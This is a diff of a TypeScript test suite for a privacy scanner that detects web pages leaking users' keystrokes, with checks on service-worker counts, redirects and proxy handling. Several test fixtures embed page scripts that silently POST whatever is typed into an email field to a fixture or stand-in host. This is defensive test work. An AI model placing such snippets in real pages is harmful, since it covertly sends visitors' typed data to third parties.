@@ -378,10 +378,11 @@ test("a network snapshot keeps worker interception totals fixed while document m
   });
   assert.ok(await collector.attach());
   cdp.emit("Page.frameNavigated", { frame: { id: "main", loaderId: "first" } });
-  cdp.emit("ServiceWorker.workerVersionUpdated", { versions: [{ scriptURL: "https://shop.example/sw.js", targetId: "sw" }] });
+  cdp.emit("ServiceWorker.workerRegistrationUpdated", { registrations: [{ registrationId: "reg", scopeURL: "https://shop.example/" }] });
+  cdp.emit("ServiceWorker.workerVersionUpdated", { versions: [{ scriptURL: "https://shop.example/sw.js", registrationId: "reg", targetId: "sw", status: "activated" }] });
   const captured = collector.snapshotNetworkEvidence(firstParty, false);
   assert.equal(captured.unresolvedServiceInterception, false);
-  cdp.emit("Network.requestWillBeSent", { requestId: "late", request: { url: firstParty, method: "GET" } });
+  cdp.emit("Network.requestWillBeSent", { requestId: "late", documentURL: firstParty, request: { url: firstParty, method: "GET" } });
   const pending = collector.snapshotNetworkEvidence(firstParty, false);
   assert.equal(pending.network.length, 0);
   assert.equal(pending.unresolvedServiceInterception, true);
@@ -425,7 +426,9 @@ test("a redirect during DNS enrichment cannot add a typing recipient outside the
     res.writeHead(200, { "Content-Type": "text/html" });
     res.end(`<!doctype html><h1>Contact</h1><input type="email"><script>
       document.querySelector("input").addEventListener("input", async ({target}) => {
-        await fetch("http://${alias}:${port}/start", { mode: "no-cors", method: "POST", body: target.value });
+        const send = path => fetch("http://${alias}:${port}/" + path, { mode: "no-cors", method: "POST", body: target.value });
+        await send("confirmed");
+        await send("start");
         await fetch("/done");
       }, { once: true });
     </script>`);
@@ -444,19 +447,21 @@ test("a redirect during DNS enrichment cannot add a typing recipient outside the
       allowLoopbackFixture: true, passiveDwellMs: 400, inputDwellMs: 500,
       adblockEngine: { check: () => false, checkWithMethod: () => false },
       resolveCnameChain: async () => {
-        // Make the second POST land between the request snapshot and DNS completion, without a timer.
+        // Release the redirect between the request snapshot and DNS completion, without a timer.
         release.resolve();
         await finished.promise;
         return { chain: ["www.google-analytics.com"], terminated: true };
       }
     }
   );
-  assert.deepEqual(receipts, [alias, "127.0.0.1"]);
+  assert.deepEqual(receipts, [alias, alias, "127.0.0.1"]);
   const arm = report.leadArm;
-  assert.deepEqual(arm.network.filter(r => r.method === "POST").map(r => r.domain), [alias]);
+  // Only the first POST had an answer at the snapshot. Later receipts
+  // cannot upgrade the open request or introduce a new recipient.
+  assert.deepEqual(arm.network.filter(r => r.method === "POST").map(r => [r.domain, r.status]), [[alias, 204], [alias, null]]);
   assert.deepEqual(arm.keystrokes.leaks.map(l => l.domain), [alias]);
   assert.equal(arm.summary.keystrokeLeaksCount, 1);
-  assert.equal(arm.probes.keystrokes.status, "complete");
+  assert.deepEqual(arm.probes.keystrokes, { status: "partial", reason: "typing-dispatch-unconfirmed" });
 });
 
 test("Chromium typing counts match receiver logs for refused, sent and repeated requests", async (t) => {
@@ -526,7 +531,9 @@ test("Chromium typing counts match receiver logs for refused, sent and repeated 
       assert.ok(!results.some(r => r.ruleId === "SBL-KEYSTROKE-EXFIL"));
       continue;
     }
-    assert.deepEqual(arm.network.filter(r => r.domain === "localhost").map(r => r.method), Array(sends).fill(method), path);
+    const responses = arm.network.filter(r => r.domain === "localhost");
+    assert.deepEqual(responses.map(r => r.method), Array(sends).fill(method), path);
+    assert.deepEqual(responses.map(r => r.status), Array(sends).fill(200), path);
     const encoding = path === "email" || path === "repeat" ? "plain-email" : "plain";
     const expected = transport ? Array(sends).fill(["localhost", transport, encoding]) : [];
     assert.deepEqual(arm.keystrokes.leaks.map(l => [l.domain, l.transport, l.encoding]), expected, path);
@@ -704,4 +711,137 @@ test("Chromium sends a canary beyond CDP capture, so the negative is partial and
     }
     assert.equal(JSON.stringify(report).includes("sblcanary"), false);
   }
+});
+
+test("worker counts follow the requesting client and withhold ambiguous scopes", async t => {
+  const cdp = Object.assign(new EventEmitter(), { async send() { return {}; }, async detach() {} });
+  const collector = new CdpSessionCollectorV3({
+    page: { workers: () => [], on() {} } as unknown as Page,
+    context: { serviceWorkers: () => [], on() {}, newCDPSession: async () => cdp } as unknown as BrowserContext,
+    firstPartyHost: "shop.example", shieldsMode: "off", adblockEngine: null, startedAtEpochMs: Date.now()
+  });
+  assert.ok(await collector.attach());
+  t.after(() => collector.detach());
+  const register = (id: string, path: string) => {
+    cdp.emit("ServiceWorker.workerRegistrationUpdated", { registrations: [
+      { registrationId: id, scopeURL: "https://shop.example/" + path }] });
+    cdp.emit("ServiceWorker.workerVersionUpdated", { versions: [
+      { registrationId: id, status: "activated", scriptURL: "https://shop.example/" + id + ".js" }] });
+  };
+  function answer(requestId: string, url: string, documentURL?: string, type = "Fetch") {
+    cdp.emit("Network.requestWillBeSent", { requestId, type, documentURL, request: { url, method: "GET" } });
+    cdp.emit("Network.responseReceived", { requestId, response: { status: 200, fromServiceWorker: true } });
+  }
+  const client = "https://shop.example/app/index";
+  cdp.emit("ServiceWorker.workerVersionUpdated", { versions: [
+    { registrationId: "one", status: "activated", scriptURL: "https://shop.example/one.js" }] });
+  answer("unknown-scope", target, client);
+  assert.equal(collector.buildServiceWorkers()[0].scope, "");
+  assert.equal(collector.buildServiceWorkers()[0].interceptedRequests, 0);
+  cdp.emit("ServiceWorker.workerRegistrationUpdated", { registrations: [
+    { registrationId: "one", scopeURL: "https://shop.example/app/" }] });
+  assert.equal(collector.buildServiceWorkers()[0].scope, "https://shop.example/app/");
+  answer("foreign", target, client);
+  assert.equal(collector.buildServiceWorkers()[0].interceptedRequests, 1);
+  answer("sibling", firstParty, client);
+  answer("document", client, target, "Document");
+  answer("missing", client);
+  answer("unrelated", client, firstParty);
+  assert.equal(collector.buildServiceWorkers()[0].interceptedRequests, 3);
+  register("two", "");
+  answer("ambiguous", target, client);
+  assert.deepEqual(collector.buildServiceWorkers().map(w => w.interceptedRequests), [3, 0]);
+  assert.equal(collector.buildNetworkRequests(firstParty).filter(r => r.fromServiceWorker).length, 7);
+});
+
+test("plain HTTP request headers alone cannot prove dispatch past the proxy", () => {
+  const trial = capture();
+  const url = target.replace("https:", "http:");
+  trial.post(canary, url);
+  trial.send("Network.requestWillBeSentExtraInfo", { requestId: "post", headers: {} });
+  assert.deepEqual(trial.inspect(), { incomplete: true, leaks: [] });
+  trial.send("Network.loadingFailed", { requestId: "post", errorText: "net::ERR_EMPTY_RESPONSE" });
+  assert.deepEqual(trial.inspect(), { incomplete: true, leaks: [] });
+  const recipient = capture();
+  recipient.post(canary, url);
+  recipient.send("Network.responseReceived", { requestId: "post", response: { status: 403 } });
+  assert.equal(recipient.inspect().leaks.length, 1, "an HTTP error response still confirms dispatch");
+
+  const redirect = capture();
+  redirect.post(canary, url);
+  redirect.post(canary, "http://other.example/end", "post", true);
+  redirect.send("Network.requestWillBeSentExtraInfo", { requestId: "post", headers: {} });
+  redirect.send("Network.requestWillBeSentExtraInfo", { requestId: "post", headers: {} });
+  assert.deepEqual(redirect.inspect().leaks.map(l => l.domain), ["tracker.example"]);
+  assert.equal(redirect.inspect().incomplete, true);
+});
+
+test("an unambiguous HTTP response status survives CORS failure and never moves to a redirect target", () => {
+  const url = "http://tracker.example/submit";
+  const extra = { requestId: "post", statusCode: 403, headers: {} };
+  const status = (trial: ReturnType<typeof capture>) => trial.collector.buildNetworkRequests(firstParty)[0].status;
+  for (const early of [true, false]) {
+    const trial = capture();
+    if (early) trial.send("Network.responseReceivedExtraInfo", extra);
+    trial.post(canary, url);
+    trial.send("Network.loadingFailed", {
+      requestId: "post", errorText: "net::ERR_FAILED", corsErrorStatus: { corsError: "MissingAllowOriginHeader" }
+    });
+    if (!early) trial.send("Network.responseReceivedExtraInfo", extra);
+    assert.equal(status(trial), 403);
+    assert.equal(trial.inspect().leaks.length, 1);
+    trial.send("Network.responseReceivedExtraInfo", extra);
+    assert.equal(status(trial), null);
+    assert.deepEqual(trial.inspect(), { incomplete: true, leaks: [] });
+  }
+  for (const statusCode of [0, 12, 1200, 200.5, "200"]) {
+    const trial = capture();
+    trial.post(canary, url);
+    trial.send("Network.responseReceivedExtraInfo", { ...extra, statusCode });
+    assert.equal(status(trial), null);
+    assert.deepEqual(trial.inspect(), { incomplete: true, leaks: [] });
+  }
+  const redirect = capture();
+  redirect.post(canary, url);
+  redirect.send("Network.responseReceivedExtraInfo", { ...extra, statusCode: 307 });
+  redirect.post(canary, "http://other.example/end", "post", true);
+  assert.equal(status(redirect), null);
+  assert.deepEqual(redirect.inspect().leaks.map(l => l.domain), ["tracker.example"]);
+  assert.equal(redirect.inspect().incomplete, true);
+});
+
+test("the loopback proxy refuses an alternate HTTP host without creating a typing finding", async t => {
+  let received = 0;
+  const server = http.createServer((req, res) => {
+    if (req.method === "POST") received++;
+    res.writeHead(200, { "Content-Type": "text/html", "Cache-Control": "no-store" });
+    res.end(`<!doctype html><h1>Contact</h1><input type="email"><script>
+      document.querySelector("input").addEventListener("input", ({target}) =>
+        fetch("http://127.0.0.1:" + location.port + "/refused",
+          { method: "POST", mode: "no-cors", body: target.value }).catch(() => {}), { once: true });
+    </script>`);
+  });
+  await new Promise<void>((resolve, reject) => server.once("error", reject).listen(0, "127.0.0.1", resolve));
+  t.after(async () => {
+    await closeSharedBrowserV3();
+    server.closeAllConnections();
+    await new Promise<void>(resolve => server.close(() => resolve()));
+  });
+  const port = (server.address() as { port: number }).port;
+  const report = await scanSiteV3({
+    url: `http://localhost:${port}/`, scrollCheck: false, activeInputProbe: true, policyCheck: false, acquisition: "cli"
+  }, {
+    allowTargetLoopback: true, disableBrowserRetry: true, passiveDwellMs: 400, inputDwellMs: 500,
+    resolveCnameChain: async () => ({ chain: [], terminated: true })
+  });
+  const arm = report.leadArm;
+  assert.equal(arm.loadOutcome, "ok");
+  assert.equal(arm.keystrokes.fieldsTyped, 1);
+  assert.equal(received, 0);
+  assert.ok(arm.network.some(r => r.domain === "127.0.0.1" && r.method === "POST" && r.status === null));
+  assert.equal(arm.probes.network.reason, "proxy-non-public-target-blocked");
+  assert.deepEqual(arm.keystrokes.leaks, []);
+  assert.equal(arm.probes.keystrokes.reason, "typing-dispatch-unconfirmed");
+  assert.deepEqual(evaluateFailOnRulesV3(report, null, ["keystrokes"]).map(v => v.kind), ["insufficient-evidence"]);
+  assert.ok(!JSON.stringify(report).includes("sblcanary"));
 });
